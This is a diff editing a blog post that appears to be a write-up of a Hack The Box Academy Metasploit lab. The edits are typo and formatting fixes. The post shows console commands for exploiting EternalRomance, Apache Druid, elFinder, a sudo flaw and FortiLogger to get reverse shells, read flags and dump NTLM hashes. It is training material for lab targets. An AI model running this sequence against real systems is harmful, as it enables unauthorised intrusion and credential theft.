@@ -58,14 +58,18 @@ In this module, we conduct a structured technical walkthrough of Metasploit. We 
 
 #### Technical Methodology & Exploit Execution:
 
-Question: What command do you use to interact with the free version of
-Metasploit?
-Answer: msfconsole
-Method: 'The msfconsole is probably the most popular interface to the Metasploit
+> **Lab Question**: What command do you use to interact with the free version of Metasploit?
+>
+> **Flag / Answer**: `msfconsole`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+'The msfconsole is probably the most popular interface to the Metasploit
 Framework (MSF).'
 
 ![Figure 1.1 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p001_01.png)
-*_Figure 1.1 — Lab execution and output verification (Page 1)_*
+*Figure 1.1 — Lab execution and output verification (Page 1)*
 
 
 ### Modules
@@ -77,7 +81,7 @@ Framework (MSF).'
 
 #### Technical Methodology & Exploit Execution:
 
-first lets open Metasploit on pwnbox:
+first let's open Metasploit on pwnbox:
 ```bash
 msfconsole
 ```
@@ -88,16 +92,16 @@ msfconsole
 
 We are in the Metasploit CLI.
 
-In the CLI, lets search for 'EternalRomance' exploit.
+In the CLI, let's search for 'EternalRomance' exploit.
 Before we do – the exploit, known as 'MS17-010', exploits a vulnerability in
-Windows SMB server, and obtain remote code exection:
+Windows SMB server, and obtain remote code execution:
 search EternalRomance
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.2 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p002_02.jpg)
-*_Figure 2.2 — Lab execution and output verification (Page 2)_*
+*Figure 2.2 — Lab execution and output verification (Page 2)*
 
 
 There are 2 options – option #0 – exploit, and option #1 – auxiliary, which
@@ -115,17 +119,17 @@ Now we will enter 'options' to see what inputs we need to place:
 options
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p003_02.png)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.3 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p003_03.jpg)
-*_Figure 3.3 — Lab execution and output verification (Page 3)_*
+*Figure 3.3 — Lab execution and output verification (Page 3)*
 
 
 We can see what is required and what is not required.
-Some of the required properties are alreadu filled with default values such aas
+Some of the required properties are already filled with default values such aas
 'LEAKATTEMPTS' or 'DBGTRACE' , we will keep them as such.
 
 The local port (LPORT) and remote port (RPORT) are also preconfigured. They
@@ -134,20 +138,20 @@ will keep as well. The RPORT is preconfigured to port 445 – SMB port.
 The local IP address (LHOST , also known as `<attacker-IP>`), and remote IP
 address (RHOSTS, also known as `<target-IP>`) – those we will have to set to our
 own pwnbox `<attacker-IP>`, and the provided target machine IP (`<target-IP>`).
-So lets do just that:
+So let's do just that:
 ```bash
 set LHOST <attacker-IP>
 set RHOSTS <target-IP>
 ```
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p004_01.jpg)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.3 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p004_03.jpg)
-*_Figure 4.3 — Lab execution and output verification (Page 4)_*
+*Figure 4.3 — Lab execution and output verification (Page 4)*
 
 
 When we are finished settings the values, it is a good practice to re-run
@@ -155,12 +159,16 @@ When we are finished settings the values, it is a good practice to re-run
 We needed to set the correct attacker-IP and target-IP addresses in order to
 obtain reverse shell that will grant us full control on the target machine.
 
-Now that all is ready, lets run the exploit. We can use:
+Now that all is ready, let's run the exploit. We can use:
 ```bash
 exploit
 ```
 or
+
+```bash
 run
+```
+
 *There are no differences between those commands. *
 
 We have a shell.
@@ -169,7 +177,7 @@ Now, as the shell session if of a windows machine, the session is 'Meterpreter' 
 a shell generated by the payload. But we will treat it as powershell (even
 though it is not exactly), and paint the meterpreter commands in sea-blue.
 
-First, lets run:
+First, let's run:
 getuid
 to determine out identity:
 
@@ -178,10 +186,10 @@ We are system! It means we can get the flag from the Adminnistrator's
 Desktop:
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 
 ```bash
@@ -196,16 +204,16 @@ Windows machine..
 ** here is some explanation about Meterpreter:
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p006_02.png)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.3 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p006_03.png)
-*_Figure 6.3 — Lab execution and output verification (Page 6)_*
+*Figure 6.3 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.4 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p006_04.png)
-*_Figure 6.4 — Lab execution and output verification (Page 6)_*
+*Figure 6.4 — Lab execution and output verification (Page 6)*
 
 
 ### Payloads
@@ -217,12 +225,12 @@ Windows machine..
 
 #### Technical Methodology & Exploit Execution:
 
-lets enter Metasploit:
+let's enter Metasploit:
 ```bash
 msfconsole
 ```
 
-and in the CLI lets look for 'Apache Druid:
+and in the CLI let's look for 'Apache Druid:
 search "Apache Druid"
 
 
@@ -239,14 +247,17 @@ set LHOST <attacker-IP>
 set RHOSTS <target-IP>
 ```
 and run the exploit
+
+```bash
 run
+```
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 
 We have a shell! This time it is linux.
-meterpreter on linux is a bit annoying, so lets get us a proper bash shell:
+meterpreter on linux is a bit annoying, so let's get us a proper bash shell:
 
 shell
 ```bash
@@ -256,36 +267,36 @@ python3 -c 'import pty; pty.spawn("/bin/bash")'
 
 We have a bash shell.
 
-Lets confirm we are root first:
+Let's confirm we are root first:
 
 We are indeed root.
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.3 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p008_03.png)
-*_Figure 8.3 — Lab execution and output verification (Page 8)_*
+*Figure 8.3 — Lab execution and output verification (Page 8)*
 
 
-Now, Lets look for the flag:
+Now, Let's look for the flag:
 ```bash
 find / -type f -name flag.txt 2>/dev/null
 ```
 
 
-The flag is in '/root/flag.txt' . lets take it:
+The flag is in '/root/flag.txt' . let's take it:
 ```bash
 cat /root/flag.txt
 ```
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 
 ### Sessions
@@ -297,7 +308,7 @@ cat /root/flag.txt
 
 #### Technical Methodology & Exploit Execution:
 
-lets enter the target machine IP in the browser URL:
+let's enter the target machine IP in the browser URL:
 
 We can see the web application name right in the tab.
 
@@ -307,10 +318,10 @@ for the tab's content:
 *
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p010_02.jpg)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 
 > **Lab Question (Page 11)**: Find the existing exploit in MSF and use it to get a shell on the target. What is the username of the user you obtained a shell with?
@@ -320,11 +331,10 @@ for the tab's content:
 
 #### Technical Methodology & Exploit Execution:
 
-lets open Metasploit and look for 'elFinder':
+let's open Metasploit and look for 'elFinder':
 ```bash
-msfconsole
+msfconsole search "elFinder"
 ```
-search "elFinder"
 
 
 We will go for exploit #3:
@@ -332,21 +342,24 @@ We will go for exploit #3:
 use 3
 ```
 
-```bash
 set RHOSTS and LHOST:
+```bash
 set LHOST <attacker-IP>
 set RHOSTS <target-IP>
 ```
 
 
 And run:
+
+```bash
 run
+```
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p011_01.jpg)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p011_02.jpg)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 
 > **Lab Question (Page 12)**: The target system has an old version of Sudo running. Find the relevant exploit and get root access to the target system. Find the flag.txt file and submit the contents of it as the answer.
@@ -356,23 +369,23 @@ run
 
 #### Technical Methodology & Exploit Execution:
 
-lets put the established meterpreter session in the background:
+let's put the established meterpreter session in the background:
 background
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p012_01.jpg)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.3 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p012_03.jpg)
-*_Figure 12.3 — Lab execution and output verification (Page 12)_*
+*Figure 12.3 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.4 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p012_04.jpg)
-*_Figure 12.4 — Lab execution and output verification (Page 12)_*
+*Figure 12.4 — Lab execution and output verification (Page 12)*
 
 
-And lets search for sudo relates exploit:
+And let's search for sudo relates exploit:
 search sudo
 
 
@@ -394,41 +407,41 @@ set LHOST <attacker-IP>
 And run:
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.3 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p013_03.jpg)
-*_Figure 13.3 — Lab execution and output verification (Page 13)_*
+*Figure 13.3 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.4 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p013_04.jpg)
-*_Figure 13.4 — Lab execution and output verification (Page 13)_*
+*Figure 13.4 — Lab execution and output verification (Page 13)*
 
 
+```bash
 run
+```
 
 
-We have a second Meterpreter session. Lets investigate:
+We have a second Meterpreter session. Let's investigate:
 
 We are root!
 
 Now, based on the assumption the flag is located at '/root' as previous times:
 
 *we can always use the technique we did at 'Payloads' section to established
-```bash
 bash shell, and find the flag. But I saw no need to repeat the process here as
-```
 well.*
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p014_02.jpg)
-*_Figure 14.2 — Lab execution and output verification (Page 14)_*
+*Figure 14.2 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.3 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p014_03.jpg)
-*_Figure 14.3 — Lab execution and output verification (Page 14)_*
+*Figure 14.3 — Lab execution and output verification (Page 14)*
 
 
 ### Meterpreter
@@ -441,19 +454,19 @@ well.*
 #### Technical Methodology & Exploit Execution:
 
 time to use a new technique – use Nmap within Metasploit.
-We will use the service 'postgresql' , lets see its current status:
+We will use the service 'postgresql' , let's see its current status:
 ```bash
 sudo service postgresql status
 ```
 
 
-Its inactive, lets start it:
+Its inactive, let's start it:
 ```bash
 sudo systemctl start postgresql
 ```
 
 
-Now that it is running, lets initiliaze the msf-database:
+Now that it is running, let's initialize the msf-database:
 ```bash
 sudo msfdb init
 ```
@@ -463,19 +476,19 @@ sudo msfdb init
 *
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.3 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p015_03.jpg)
-*_Figure 15.3 — Lab execution and output verification (Page 15)_*
+*Figure 15.3 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.4 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p015_04.jpg)
-*_Figure 15.4 — Lab execution and output verification (Page 15)_*
+*Figure 15.4 — Lab execution and output verification (Page 15)*
 
 
-Now that the msf-database – lets run it:
+Now that the msf-database – let's run it:
 ```bash
 sudo msfdb run
 ```
@@ -489,12 +502,9 @@ capable to run nmap scan and store it.
 
 The advantage of nmap within Metasploit over regular nmap – is that
 Metasploit saves the captured services for further investigation.
-(of course it isn't necessary, and we can look manually the nmap results for
-```bash
-exploits to test on metasploit, but it is a nice feature)
-```
+(of course it isn't necessary, and we can look manually the nmap results for exploits to test on metasploit, but it is a nice feature)
 
-Anyway, lets run the scan:
+Anyway, let's run the scan:
 db_nmap -sV -p- -T5 -A `<target-IP>`
 
 
@@ -502,33 +512,33 @@ db_nmap -sV -p- -T5 -A `<target-IP>`
 *
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p016_01.jpg)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p016_02.jpg)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.3 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p016_03.jpg)
-*_Figure 16.3 — Lab execution and output verification (Page 16)_*
+*Figure 16.3 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.4 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p016_04.jpg)
-*_Figure 16.4 — Lab execution and output verification (Page 16)_*
+*Figure 16.4 — Lab execution and output verification (Page 16)*
 
 
 We don't really need to look at the nmap scan result, as all of the results are
-saved in the msf-database,  lets take a look:
+saved in the msf-database,  let's take a look:
 services
 
 
 There are several services, we go for the IIS service ('Internet Information
-Services' – basically windows apache/nginx). Lets open it in the browser:
+Services' – basically windows apache/nginx). Let's open it in the browser:
 
-The website is 'FortiLogger' web logger . Lets see if it has any vulnerabilities:
+The website is 'FortiLogger' web logger . Let's see if it has any vulnerabilities:
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p017_01.jpg)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p017_02.png)
-*_Figure 17.2 — Lab execution and output verification (Page 17)_*
+*Figure 17.2 — Lab execution and output verification (Page 17)*
 
 
 search FortiLogger
@@ -540,7 +550,7 @@ use 0
 ```
 
 
-Lets set the attacker machine and target machine:
+Let's set the attacker machine and target machine:
 ```bash
 set RHOSTS <target-IP>
 set LHOST <attacker-IP>
@@ -548,21 +558,21 @@ run
 ```
 
 
-And we have a shell! Lets see what is our user
+And we have a shell! Let's see what is our user
 
 Its system!
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p018_01.jpg)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p018_02.jpg)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.3 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p018_03.png)
-*_Figure 18.3 — Lab execution and output verification (Page 18)_*
+*Figure 18.3 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.4 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p018_04.jpg)
-*_Figure 18.4 — Lab execution and output verification (Page 18)_*
+*Figure 18.4 — Lab execution and output verification (Page 18)*
 
 
 > **Lab Question (Page 19)**: Retrieve the NTLM password hash for the "htb-student" user . Submit the hash as the answer .
@@ -572,7 +582,7 @@ Its system!
 
 #### Technical Methodology & Exploit Execution:
 
-in the established meterpreter session – lets dump the hash:
+in the established meterpreter session – let's dump the hash:
 hashdump
 
 
@@ -580,7 +590,7 @@ We go for the 4th line – 'htb-student', and take the last hash (separated with
 colon).
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p019_01.jpg)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 
 ---
